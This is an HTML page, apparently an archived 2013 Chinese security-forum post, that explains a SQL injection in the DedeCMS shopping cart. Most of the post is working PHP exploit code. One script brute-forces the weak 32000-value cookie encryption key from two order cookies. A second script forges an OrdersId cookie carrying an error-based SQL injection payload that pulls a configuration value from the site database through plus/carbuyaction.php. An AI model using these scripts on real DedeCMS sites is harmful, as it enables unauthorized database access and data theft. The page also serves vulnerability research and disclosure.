@@ -1,0 +1,303 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>Dedecms 注入漏洞</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>Dedecms 注入漏洞</h1>
+
+<div class="meta">
+
+作者：godblack
+
+<br>
+
+发布时间：2013-02-10 14:48:21
+
+<br>
+
+浏览：5719
+
+&nbsp;&nbsp;
+
+评论：30
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">Dedecms 注入漏洞</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-02-10 14:48:21</span>
+<span class="meta_comments"><a href="articles-21985.html#comments">30</a></span>
+                        <span class="meta_author"><a href="members-profile-4976.html" title="godblack" rel="author" class="article-meta-data"><i class="fa fa-user"></i>godblack</a></span>
+                        <span class="meta_eyes">5719</span>
+                        <span class="meta_thumbs_up">3</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">在 include/shopcar.class.php中<br>
+先看一下这个shopcar类是如何生成cookie的<div id="code0"><pre><code class="php">&nbsp; &nbsp;&nbsp; &nbsp;function saveCookie($key,$value)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; if(is_array($value))<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$value = $this-&gt;enCrypt($this-&gt;enCode($value));<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; }<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; else<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$value = $this-&gt;enCrypt($value);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; }<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; setcookie($key,$value,time()+36000,'/');<br>
+&nbsp; &nbsp;&nbsp; &nbsp;}</code></pre></div>简单的说，$key就是cookie的key，value就是value，enCode的作用是将array类型转变为a=yy&amp;b=cc&amp;d=know这样的类型，关键是enCrypt函数<div id="code1"><pre><code class="php">&nbsp; &nbsp;&nbsp; &nbsp;function enCrypt($txt)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; srand((double)microtime() * 1000000);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $encrypt_key = md5(rand(0, 32000));<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $ctr = 0;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $tmp = '';<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; for($i = 0; $i &lt; strlen($txt); $i++)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$ctr = $ctr == strlen($encrypt_key) ? 0 : $ctr;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$tmp .= $encrypt_key[$ctr].($txt[$i] ^ $encrypt_key[$ctr++]);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; }<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; return base64_encode($this-&gt;setKey($tmp));<br>
+&nbsp; &nbsp;&nbsp; &nbsp;}<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;function setKey($txt)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; global $cfg_cookie_encode;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $encrypt_key = md5(strtolower($cfg_cookie_encode));<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $ctr = 0;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $tmp = '';<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; for($i = 0; $i &lt; strlen($txt); $i++)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$ctr = $ctr == strlen($encrypt_key) ? 0 : $ctr;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$tmp .= $txt[$i] ^ $encrypt_key[$ctr++];<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; }<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; return $tmp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;}</code></pre></div>enCrypt的参数$txt 我们是可知的，返回值就是cookie的值，这个我们也是可知的<br>
+然后到了enCrypt调用 setKey时的参数$tmp，这个参数在某种意义上，我们也是可知的，因为$encrypt_key = md5(rand(0, 32000));只有32000种可能，我们可以推出32000种可能的$tmp，从而推出32000种可能的md5(strtolower($cfg_cookie_encode))，对了，忘记说了，我们的目的是推测出setKey中$encrypt_key的值，然后才能任意构造出购物车的cookie，从推出的32000种md5(strtolower($cfg_cookie_encode))，简单过滤掉非字母数字的key，就只剩下几百个可能的key，然后我们再从新下一次订单，然后再获取几百个可能的key，然后取交集，得到最终key。<br>
+具体代码如下：<div id="code2"><pre><code class="php">&lt;?php<br>
+<br>
+$cookie1 = "X2lRPFNlCmlWc1cvAHNXMABjAToHbVcyB3ZXJFIwA20LIAlzU2ULPARyAmQGIVU5VyJbfFVsBiYNN1dsUG0DIl90UTFTLAo3VjBXYgBvVzgAZAEqBz9XagclVzBSbw=="; // here is the first cookie,change here <br>
+$cookie2 = "ADYCb1RiBmUDJghwUyAFYlIxW2BROwhtVCUIe1AyC2UOJVMpADYBNgJ0AmRUcw5iAncAJ1JrCSlQalBrAj8CIwArAmJUKwY7A2UIPVM8BWpSNltwUWkINVR2CG9QbQ=="; // here is the second cookie ,change here<br>
+$plantxt = "id=2&amp;price=0&amp;units=fun&amp;buynum=1&amp;title=naduohua1"; // here is the text , change here<br>
+<br>
+<br>
+function reStrCode($code,$string)<br>
+{<br>
+&nbsp; &nbsp; $code = base64_decode($code);<br>
+&nbsp; &nbsp; $key = "";&nbsp; &nbsp;<br>
+&nbsp; &nbsp; for($i=0 ; $i&lt;32 ; $i++)<br>
+&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$key .= $string[$i] ^ $code[$i];<br>
+&nbsp; &nbsp; }<br>
+&nbsp; &nbsp; return $key;<br>
+}<br>
+<br>
+function getKeys($cookie,$plantxt)<br>
+{<br>
+&nbsp; &nbsp; $tmp = $cookie;<br>
+&nbsp; &nbsp; $results = array();<br>
+&nbsp; &nbsp; for($j=0 ; $j &lt; 32000; $j++)<br>
+&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$txt = $plantxt;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$ctr = 0;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$tmp = '';<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$encrypt_key = md5($j);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;for($i =0; $i &lt; strlen($txt); $i ++)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;{ <br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$ctr = $ctr == strlen($encrypt_key) ? 0 : $ctr;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$tmp .= $encrypt_key[$ctr].($txt[$i] ^ $encrypt_key[$ctr++]);&nbsp; &nbsp; <br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$string = $tmp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$code = $cookie;&nbsp; &nbsp;&nbsp; &nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$result = reStrCode($code,$string);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if(eregi('^[a-z0-9]+$',$result))<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;echo $result."\n";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$results[] = $result;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp; }<br>
+&nbsp; &nbsp; return $results;&nbsp;&nbsp;<br>
+}<br>
+<br>
+$results1 = getKeys($cookie1,$plantxt);<br>
+$results2 = getKeys($cookie2,$plantxt);<br>
+<br>
+<br>
+print "\n--------------------real key--------------------------\n";<br>
+foreach($results1 as $test1)<br>
+{<br>
+&nbsp; &nbsp; foreach($results2 as $test2)<br>
+&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if($test1 == $test2)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;echo $test1."\n";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp; }<br>
+}&nbsp;&nbsp;<br>
+<br>
+?&gt;</code></pre></div>cookie1 和 cookie2 是我下了两次订单后分别生成的cookie，<br>
+plantxt可以根据页面来自己推算，大概就是这个格式：id=2&amp;price=0&amp;units=fun&amp;buynum=1&amp;title=naduohua1<br>
+<br>
+然后推算出md5(strtolower($cfg_cookie_encode))<br>
+<br>
+得到这个key之后，我们就可以构造任意购物车的cookie<br>
+<br>
+接着看<div id="code3"><pre><code class="php">class MemberShops<br>
+{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;var $OrdersId;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;var $productsId;<br>
+&nbsp;&nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;function __construct()<br>
+&nbsp; &nbsp;&nbsp; &nbsp;{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $this-&gt;OrdersId = $this-&gt;getCookie("OrdersId");<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; if(empty($this-&gt;OrdersId))<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$this-&gt;OrdersId = $this-&gt;MakeOrders();<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; }<br>
+&nbsp; &nbsp;&nbsp; &nbsp;}</code></pre></div>发现OrderId是从cookie里面获取的<br>
+然后<br>
+/plus/carbuyaction.php中的<div id="code4"><pre><code class="php">$cart&nbsp; &nbsp; = new MemberShops();<br>
+$OrdersId = $cart-&gt;OrdersId;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;//本次记录的订单号<br>
+......<br>
+$rows = $dsql-&gt;GetOne("SELECT `oid` FROM #@__shops_orders WHERE oid='$OrdersId' LIMIT 0,1");</code></pre></div>接着我们就可以注入了<br>
+通过利用下面代码生成cookie：<div id="code5"><pre><code class="php">&lt;?php<br>
+<br>
+$txt = "1' or 1=@`\'` and (SELECT 1 FROM (select count(*),concat(floor(rand(0)*2),(substring((select value from #@__sysconfig where aid=3),1,62)))a from information_schema.tables group by a)b) or 1=@`\'` or '1'='1";<br>
+<br>
+$encrypt_key = "9f09293b7419ed68448fb51d5b174834";&nbsp; &nbsp;// here is the key, please change here<br>
+<br>
+&nbsp; &nbsp; function setKey($txt)<br>
+&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;global $encrypt_key;&nbsp; &nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$ctr = 0;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$tmp = '';<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;for($i = 0; $i &lt; strlen($txt); $i++)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$ctr = $ctr == strlen($encrypt_key) ? 0 : $ctr;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$tmp .= $txt[$i] ^ $encrypt_key[$ctr++];<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;return $tmp;<br>
+&nbsp; &nbsp; }<br>
+<br>
+&nbsp; &nbsp; function enCrypt($txt)<br>
+&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;srand((double)microtime() * 1000000);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$encrypt_key = md5(rand(0, 32000));<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$ctr = 0;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$tmp = '';<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;for($i = 0; $i &lt; strlen($txt); $i++)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$ctr = $ctr == strlen($encrypt_key) ? 0 : $ctr;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$tmp .= $encrypt_key[$ctr].($txt[$i] ^ $encrypt_key[$ctr++]);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;return base64_encode(setKey($tmp));<br>
+&nbsp; &nbsp; }<br>
+<br>
+for($dest =0;$dest = enCrypt($txt);)<br>
+{<br>
+&nbsp; &nbsp; if(!strpos($dest,'+'))<br>
+&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;break;<br>
+&nbsp; &nbsp; }<br>
+}<br>
+<br>
+echo $dest."\n";<br>
+<br>
+?&gt;</code></pre></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/49/76_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-4976.html"><span class="gif_csc" style="color: #9400D3; text-shadow: 2px 2px 5px #9400D3; font-weight: 800;">godblack</span></a><span class="posts">494篇文章</span><span class="posts">1209篇回复</span><span class="verify"><img src="/images/certification.png" alt="T00ls认证专家。" title="T00ls认证专家。"></span>
+        <p><span class="vcard author"><span class="fn">一个高尚的人，一个纯粹的人，一个有道德的人，一个脱离了低级趣味的人，一个有益于人民的人。</span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
